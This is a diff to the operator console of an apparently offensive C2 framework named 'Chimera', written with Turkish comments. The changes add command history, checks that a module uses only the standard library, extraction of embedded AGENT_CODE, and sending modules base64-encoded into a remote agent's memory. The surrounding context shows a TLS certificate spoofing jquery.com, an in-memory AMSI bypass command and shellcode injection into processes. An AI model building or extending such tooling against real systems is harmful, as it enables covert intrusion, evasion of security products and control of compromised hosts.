@@ -5,6 +5,7 @@ Gelecekteki C2 (AES-256-GCM / ECDH) protokolüne hazırlık içerir.
 """
 
 import ast
+import atexit
 import base64
 import contextlib
 import os
@@ -19,6 +20,11 @@ from datetime import datetime
 from pathlib import Path
 from typing import Any
 
+try:  # Ok tuşları ve geçmiş için satır düzenleme (Windows'ta yok).
+    import readline
+except ImportError:  # pragma: no cover - platform bağımlı
+    readline = None  # type: ignore[assignment]
+
 from rich import print
 
 from core.cont import CERTS_DIR
@@ -31,6 +37,9 @@ KEY_FILE = os.path.join(CERTS_DIR, "server.key")
 
 # openssl subj değeri (kendi kendine imzalı sertifika)
 CERT_SUBJECT = "/C=US/ST=California/L=San Francisco/O=jQuery Inc/CN=jquery.com"
+
+# Chimera shell komut geçmişi (ok tuşlarıyla geri çağırma).
+HISTORY_FILE = os.path.join(os.path.dirname(CERTS_DIR), "chimera_history")
 
 
 def _project_root() -> Path:
@@ -55,45 +64,233 @@ def _module_summary(source: str) -> str:
     return doc.strip().splitlines()[0] if doc.strip() else ""
 
 
-def discover_local_modules(
-    base_dir: Path | str | None = None,
-) -> list[dict[str, str]]:
+def _top_level_imports(tree: ast.Module) -> set[str]:
+    """Modülün üst seviye import ettiği kök paket adlarını toplar."""
+    names: set[str] = set()
+    for node in tree.body:
+        if isinstance(node, ast.Import):
+            for alias in node.names:
+                names.add(alias.name.split(".")[0])
+        elif isinstance(node, ast.ImportFrom) and node.level == 0 and node.module:
+            names.add(node.module.split(".")[0])
+    return names
+
+
+def _defines_agent_code(tree: ast.Module) -> bool:
+    """Modül, hedefe gönderilen AGENT_CODE kaynağını gömüyor mu?"""
+    for node in tree.body:
+        if isinstance(node, ast.Assign):
+            targets = node.targets
+        elif isinstance(node, ast.AnnAssign):
+            targets = [node.target]
+        else:
+            continue
+        if any(isinstance(t, ast.Name) and t.id == "AGENT_CODE" for t in targets):
+            return True
+    return False
+
+
+def analyze_local_module(path: Path | str) -> dict[str, Any]:
     """
-    Yerel olarak yüklenebilecek Chimera modüllerini listeler.
+    Bir .py dosyasının ajana doğrudan yüklenebilir olup olmadığını analiz eder.
+
+    Returns:
+        dict: `name`, `path`, `summary`, `imports`, `non_stdlib`, `bridge`,
+        `error` alanları.
+    """
+    module_path = Path(path)
+    info: dict[str, Any] = {
+        "name": module_path.stem,
+        "path": str(module_path),
+        "summary": "",
+        "imports": [],
+        "non_stdlib": [],
+        "bridge": False,
+        "error": "",
+    }
+
+    try:
+        source = module_path.read_text(encoding="utf-8", errors="ignore")
+    except OSError as exc:
+        info["error"] = str(exc)
+        return info
+
+    info["summary"] = _module_summary(source)
+
+    try:
+        tree = ast.parse(source)
+    except SyntaxError as exc:
+        info["error"] = f"sözdizimi hatası: {exc.msg} ({exc.lineno}. satır)"
+        return info
+
+    stdlib = getattr(sys, "stdlib_module_names", frozenset())
+    info["imports"] = sorted(_top_level_imports(tree))
+    info["non_stdlib"] = sorted(
+        name for name in info["imports"] if name not in stdlib
+    )
+    info["bridge"] = _defines_agent_code(tree)
+
+    if info["bridge"]:
+        # Framework post modülünün dosyası operatörde çalışır; ajana yalnızca
+        # gömülü AGENT_CODE gider. Bu yüzden import kontrolü ona yapılır.
+        agent_code = _extract_agent_code(module_path) or ""
+        info["agent_code_bytes"] = len(agent_code.encode("utf-8"))
+        try:
+            agent_tree = ast.parse(agent_code)
+        except SyntaxError as exc:
+            info["agent_error"] = f"sözdizimi hatası: {exc.msg}"
+        else:
+            agent_imports = sorted(_top_level_imports(agent_tree))
+            info["agent_imports"] = agent_imports
+            info["agent_non_stdlib"] = [
+                name for name in agent_imports if name not in stdlib
+            ]
+
+    return info
+
+
+def discover_local_modules(base_dir: Path | str | None = None) -> list[dict[str, Any]]:
+    """
+    Yerel olarak yüklenebilecek Chimera modüllerini analiz ederek listeler.
 
     Args:
         base_dir (Path | str | None): Taranacak dizin. Verilmezse
             `modules/post/chimera/` kullanılır.
 
     Returns:
-        list[dict[str, str]]: `name`, `path`, `summary` alanlarını içeren kayıtlar.
+        list[dict[str, Any]]: `analyze_local_module()` kayıtları.
     """
     base = Path(base_dir) if base_dir else _default_module_dir()
     if not base.is_dir():
         return []
 
-    modules: list[dict[str, str]] = []
+    modules: list[dict[str, Any]] = []
     for path in sorted(base.glob("*.py")):
         if path.name.startswith("_"):
             continue
-        try:
-            source = path.read_text(encoding="utf-8", errors="ignore")
-        except OSError:
-            continue
-        modules.append(
-            {
-                "name": path.stem,
-                "path": str(path),
-                "summary": _module_summary(source),
-            }
-        )
+        modules.append(analyze_local_module(path))
     return modules
 
 
+def _extract_agent_code(path: Path | str) -> str | None:
+    """Framework post modülündeki gömülü AGENT_CODE kaynağını çıkarır."""
+    try:
+        source = Path(path).read_text(encoding="utf-8", errors="ignore")
+        tree = ast.parse(source)
+    except (OSError, SyntaxError):
+        return None
+
+    for node in tree.body:
+        if isinstance(node, ast.Assign):
+            is_agent_code = any(
+                isinstance(t, ast.Name) and t.id == "AGENT_CODE" for t in node.targets
+            )
+            value = node.value
+        elif isinstance(node, ast.AnnAssign):
+            is_agent_code = (
+                isinstance(node.target, ast.Name) and node.target.id == "AGENT_CODE"
+            )
+            value = node.value
+        else:
+            continue
+
+        if is_agent_code and isinstance(value, ast.Constant) and isinstance(value.value, str):
+            return value.value
+    return None
+
+
+def _resolve_local_module_target(target: str) -> Path | None:
+    """Modül adını veya dosya yolunu yerel bir dosya/dizin yoluna çözer."""
+    cleaned = target.strip(" ,\"'")
+    if not cleaned:
+        return None
+
+    candidate = Path(cleaned)
+    if candidate.exists():
+        return candidate
+
+    if "/" not in cleaned and "\\" not in cleaned:
+        filename = cleaned if cleaned.endswith(".py") else f"{cleaned}.py"
+        in_default = _default_module_dir() / filename
+        if in_default.exists():
+            return in_default
+
+    return None
+
+
+def _normalize_module_name(raw: str) -> str:
+    """Yol, .py uzantısı veya sondaki noktalama işaretlerinden modül adını ayırır."""
+    cleaned = raw.strip(" ,\"'")
+    if not cleaned:
+        return ""
+    if cleaned.endswith(".py") or "/" in cleaned or "\\" in cleaned:
+        return Path(cleaned).stem
+    return cleaned
+
+
+def module_load_blocker(info: dict[str, Any], force: bool = False) -> str | None:
+    """
+    Modülün ajana gönderilmesini engelleyen nedeni döndürür.
+
+    Args:
+        info (dict): `analyze_local_module()` çıktısı.
+        force (bool): True ise stdlib dışı import uyarısı engel olmaz.
+
+    Returns:
+        str | None: Engel varsa açıklama, yoksa None.
+    """
+    if info.get("error"):
+        return f"[!] Modül analiz edilemedi: {info['error']}"
+
+    if info.get("bridge"):
+        name = info["name"]
+        if info.get("agent_error"):
+            return (
+                f"[!] '{name}' gömülü AGENT_CODE ayrıştırılamadı: {info['agent_error']}\n"
+                "    Modül dosyasını düzeltin."
+            )
+        agent_non_stdlib = info.get("agent_non_stdlib") or []
+        if not info.get("agent_code_bytes"):
+            return (
+                f"[!] '{name}' içinde gönderilebilir AGENT_CODE bulunamadı.\n"
+                "    Bu modülü framework üzerinden çalıştırın: "
+                f"use post/chimera/{name} → set SESSION <id> → run"
+            )
+        if agent_non_stdlib and not force:
+            names = ", ".join(agent_non_stdlib)
+            return (
+                f"[!] '{name}' gömülü AGENT_CODE hedefte bulunmayan kütüphaneler "
+                f"içe aktarıyor: {names}\n"
+                "    Hedefte yalnızca Python standart kütüphanesi varsayılır; "
+                "pip ile kurulum yapılmaz."
+            )
+        # Köprü modülü: dosya değil, yalnızca AGENT_CODE gönderilir.
+        return None
+
+    if info.get("non_stdlib") and not force:
+        names = ", ".join(info["non_stdlib"])
+        return (
+            f"[!] '{info['name']}' hedefte bulunmayan kütüphaneler içe aktarıyor: {names}\n"
+            "    Hedefte yalnızca Python standart kütüphanesi varsayılır; pip ile kurulum yapılmaz.\n"
+            "    Yine de göndermek için: loadmodule --force <ad_veya_yol>"
+        )
+
+    return None
+
+
+def _display_path(path: Path | str) -> str:
+    """Yolu proje köküne göre kısaltır; dışındaysa mutlak yolu döndürür."""
+    candidate = Path(path)
+    try:
+        return str(candidate.resolve().relative_to(_project_root()))
+    except ValueError:
+        return str(candidate)
+
+
 def format_local_modules(
-    modules: list[dict[str, str]], base_dir: Path | str | None = None
+    modules: list[dict[str, Any]], base_dir: Path | str | None = None
 ) -> str:
-    """Yüklenebilir modül listesini kullanıcıya gösterilecek metne çevirir."""
+    """Modül listesini yükleme türüne göre gruplayıp metne çevirir."""
     base = Path(base_dir) if base_dir else _default_module_dir()
     if not modules:
         return (
@@ -101,15 +298,60 @@ def format_local_modules(
             "    loadmodule <dosya.py> ile istediğiniz yolu verebilirsiniz."
         )
 
-    width = max(len(item["name"]) for item in modules)
-    lines = [f"[*] Yüklenebilir yerel modüller ({base}):"]
-    for item in modules:
-        summary = f" — {item['summary']}" if item["summary"] else ""
-        lines.append(f"  {item['name']:<{width}}  {item['path']}{summary}")
-    lines.append("")
-    lines.append("Yükle   : loadmodule <yol>")
-    lines.append("Çalıştır: runmodule <ad> [fonksiyon]")
-    lines.append("Yüklüleri gör: listmodules")
+    loadable = [
+        m
+        for m in modules
+        if not m.get("bridge") and not m.get("non_stdlib") and not m.get("error")
+    ]
+    bridges = [m for m in modules if m.get("bridge")]
+
+    loadable_ids = {id(m) for m in loadable}
+    bridge_ids = {id(m) for m in bridges}
+    others = [m for m in modules if id(m) not in loadable_ids | bridge_ids]
+
+    width = max(len(m["name"]) for m in modules)
+    lines: list[str] = []
+
+    def add_group(title: str, items: list[dict[str, Any]], note: str = "") -> None:
+        if not items:
+            return
+        lines.append(f"[*] {title}:")
+        for item in items:
+            summary = f" — {item['summary']}" if item.get("summary") else ""
+            detail = ""
+            non_stdlib = item.get("non_stdlib") or []
+            if non_stdlib and not item.get("bridge"):
+                detail = f" (hedefte yok: {', '.join(non_stdlib)})"
+            if item.get("error"):
+                detail = f" ({item['error']})"
+            lines.append(
+                f"  {item['name']:<{width}}  {_display_path(item['path'])}"
+                f"{summary}{detail}"
+            )
+        if note:
+            lines.append(f"  → {note}")
+        lines.append("")
+
+    add_group(
+        "Doğrudan yüklenebilir agent modülleri",
+        loadable,
+        "loadmodule <ad_veya_yol>",
+    )
+    add_group(
+        "Framework post modülleri (yalnızca AGENT_CODE gönderilir)",
+        bridges,
+        "loadmodule <ad_veya_yol>  →  runmodule <ad> [fonksiyon]",
+    )
+    add_group(
+        "Diğer dosyalar (hedefte eksik kütüphane olabilir)",
+        others,
+        "loadmodule --force <ad_veya_yol>",
+    )
+
+    lines.append(
+        "Komutlar: modules | loadmodule <ad_veya_yol> | runmodule <ad> [fonksiyon] | listmodules"
+    )
+    lines.append("Örnek   : loadmodule enum_system  →  runmodule enum_system run")
     return "\n".join(lines)
 
 
@@ -521,6 +763,38 @@ class Handler(BaseHandler):
         # C2 bağlantısı (self.client_sock) DOKUNULMAZ
         # Session silinmez — chimera prompt'a doğrudan dönülür
 
+    _history_hook_registered = False
+
+    def _enable_line_editing(self) -> None:
+        """Ok tuşları, geçmiş ve dosya tamamlama için readline'ı hazırlar."""
+        if readline is None or not sys.stdin.isatty():
+            return
+
+        history_path = Path(HISTORY_FILE)
+        with contextlib.suppress(OSError):
+            history_path.parent.mkdir(parents=True, exist_ok=True)
+            readline.read_history_file(history_path)
+
+        readline.set_history_length(1000)
+        # Tab ile dosya yolu tamamlama (macOS libedit ve GNU readline uyumlu).
+        doc = readline.__doc__ or ""
+        if "libedit" in doc:
+            readline.parse_and_bind("bind ^I rl_complete")
+        else:
+            readline.parse_and_bind("tab: complete")
+
+        if not Handler._history_hook_registered:
+            atexit.register(self._save_history)
+            Handler._history_hook_registered = True
+
+    @staticmethod
+    def _save_history() -> None:
+        """Komut geçmişini diske yazar."""
+        if readline is None:
+            return
+        with contextlib.suppress(OSError):
+            readline.write_history_file(HISTORY_FILE)
+
     def interactive_session(self):
         """Basit interaktif komut satırı."""
         print("-" * 50)
@@ -529,6 +803,8 @@ class Handler(BaseHandler):
         )
         print("[*] Modül listesi: 'modules' | Tüm komutlar: 'help'")
         print("-" * 50)
+
+        self._enable_line_editing()
 
         while True:
             try:
@@ -544,6 +820,20 @@ class Handler(BaseHandler):
                     continue
 
                 cmd_lower = cmd.lower()
+
+                # Kullanıcının sık yazdığı "load ..." önekini hedef shell'e göndermeden yakala.
+                if cmd_lower.startswith("load "):
+                    remainder = cmd.split(None, 1)[1].strip()
+                    if remainder == "modules" or remainder.lower().startswith("list "):
+                        print(format_local_modules(discover_local_modules()))
+                        continue
+                    if remainder.lower().startswith("module "):
+                        remainder = remainder.split(None, 1)[1].strip()
+                    if remainder and _resolve_local_module_target(remainder) is not None:
+                        print(
+                            f"[!] 'load' Chimera komutu değil; doğrusu: loadmodule {remainder}"
+                        )
+                        continue
 
                 if cmd_lower in ["exit", "quit"]:
                     # Session'ı kapat
@@ -602,10 +892,18 @@ class Handler(BaseHandler):
   <komut>               - Sistem komutu çalıştır (örn: whoami, ipconfig)
 
 [Modül Yönetimi]
-  modules               - Yüklenebilir yerel modülleri listele
-  loadmodule <file>     - Python modülünü hafızaya yükle (boş bırakılırsa liste)
-  runmodule <name> [func] - Yüklü modülü çalıştır (func yoksa 'run')
-  listmodules           - Hedefte yüklü modülleri ve fonksiyonlarını listele
+  modules                 - Yerel modülleri tipe göre listele
+  loadmodule [--force] <ad|yol> - Modülü hafızaya yükle (boşsa liste)
+  runmodule <ad> [fonk]   - Yüklü modülü çalıştır (fonk yoksa 'run')
+  listmodules             - Hedefte yüklü modülleri ve fonksiyonlarını listele
+
+  İki modül türü:
+    1) Doğrudan ajan modülü: tek .py, yalnızca stdlib → loadmodule <yol>
+    2) Framework post modülü: dosya core.* import eder; loadmodule yalnızca
+       gömülü AGENT_CODE'u gönderir → loadmodule <ad> → runmodule <ad> run
+       (framework konsolunda: use post/chimera/<ad> → set SESSION <id> → run)
+  Hedefe kütüphane kurulmaz; üçüncü parti import engellenir.
+  Bilinçli bypass: loadmodule --force <yol>
 
 [Evasion & Persistence]
   amsi_bypass           - Windows AMSI korumasını bellekte patchle (Bypass)
@@ -639,44 +937,93 @@ class Handler(BaseHandler):
                     print(format_local_modules(discover_local_modules()))
                     continue
 
-                # Modül Yükleme: Yerel Python dosyasını uzak ajanın belleğine yükle
+                # Modül Yükleme: Yerel Python dosyasını (veya adını) uzak ajanın belleğine yükle
                 if cmd_lower.startswith("loadmodule "):
                     try:
-                        parts = cmd.split(" ", 1)
-                        if len(parts) < 2:
-                            print("[!] Kullanım: loadmodule <local_file_path>")
+                        raw_args = cmd.split(" ", 1)[1].strip()
+                        tokens = raw_args.split()
+                        force_load = "--force" in tokens
+                        target_tokens = [t for t in tokens if t != "--force"]
+                        target_arg = " ".join(target_tokens).strip()
+                        if not target_arg:
+                            print("[!] Kullanım: loadmodule [--force] <modül_adı_veya_yol>")
                             continue
 
-                        file_path = parts[1].strip()
-                        if os.path.isdir(file_path):
+                        resolved = _resolve_local_module_target(target_arg)
+                        if resolved is None:
+                            print(
+                                f"[!] Modül veya dosya bulunamadı: {target_arg}\n"
+                                "    Kullanılabilir modüller için: modules"
+                            )
+                            continue
+
+                        if resolved.is_dir():
                             print(
                                 format_local_modules(
-                                    discover_local_modules(file_path), file_path
+                                    discover_local_modules(resolved), resolved
                                 )
                             )
                             continue
-                        if not os.path.exists(file_path):
-                            print(f"[!] Dosya bulunamadı: {file_path}")
+
+                        info = analyze_local_module(resolved)
+                        blocker = module_load_blocker(info, force=force_load)
+                        if blocker:
+                            print(blocker)
                             continue
 
-                        # Dosyayı oku ve encode et
-                        with open(file_path, "rb") as f:
-                            file_content = f.read()
-                            b64_content = base64.b64encode(file_content).decode("utf-8")
+                        # Köprü modülünün dosyası operatör tarafındadır; ajana
+                        # yalnızca gömülü stdlib AGENT_CODE gönderilir (zorla bile).
+                        if info.get("bridge"):
+                            agent_code = _extract_agent_code(resolved)
+                            if not agent_code:
+                                print(
+                                    f"[!] '{info['name']}' içinde gönderilebilir AGENT_CODE yok.\n"
+                                    "    Framework üzerinden çalıştırın: "
+                                    f"use post/chimera/{info['name']} → set SESSION <id> → run"
+                                )
+                                continue
+                            payload_bytes = agent_code.encode("utf-8")
+                            print(
+                                f"[*] '{info['name']}' framework köprüsü; yalnızca stdlib "
+                                f"AGENT_CODE gönderiliyor ({len(payload_bytes)} bytes)."
+                            )
+                        else:
+                            payload_bytes = resolved.read_bytes()
 
-                        # Dosya adından modül adı türet (uzantısız)
-                        filename = os.path.basename(file_path)
-                        module_name = os.path.splitext(filename)[0]
+                        b64_content = base64.b64encode(payload_bytes).decode("utf-8")
+                        module_name = resolved.stem
 
                         # Yeni komutu hazırla
                         print(
-                            f"[*] Modül gönderiliyor: {module_name} ({len(file_content)} bytes)"
+                            f"[*] Modül gönderiliyor: {module_name} ({len(payload_bytes)} bytes)"
                         )
                         cmd = f"loadmodule {module_name} {b64_content}"
 
                     except Exception as e:
                         print(f"[!] Modül hazırlama hatası: {e!s}")
                         continue
+
+                # Modül Çalıştırma: kullanım yardımı ve ad normalizasyonu
+                if cmd_lower == "runmodule":
+                    print(
+                        "[!] Kullanım: runmodule <modül_adı> [fonksiyon]\n"
+                        "    Örnek : runmodule example_post run\n"
+                        "    Yüklü modüller: listmodules | Yerel modüller: modules"
+                    )
+                    continue
+
+                if cmd_lower.startswith("runmodule "):
+                    run_parts = cmd.split()
+                    if len(run_parts) >= 2:
+                        norm_name = _normalize_module_name(run_parts[1])
+                        if not norm_name:
+                            print("[!] Kullanım: runmodule <modül_adı> [fonksiyon]")
+                            continue
+                        run_parts[0] = "runmodule"
+                        run_parts[1] = norm_name
+                        if len(run_parts) >= 3:
+                            run_parts[2] = run_parts[2].strip(" ,\"'")
+                        cmd = " ".join(run_parts)
 
                 # Process Injection: Shellcode dosyasını oku ve enjekte et
                 # Kullanım: inject_shellcode <PID> <local_shellcode_file>
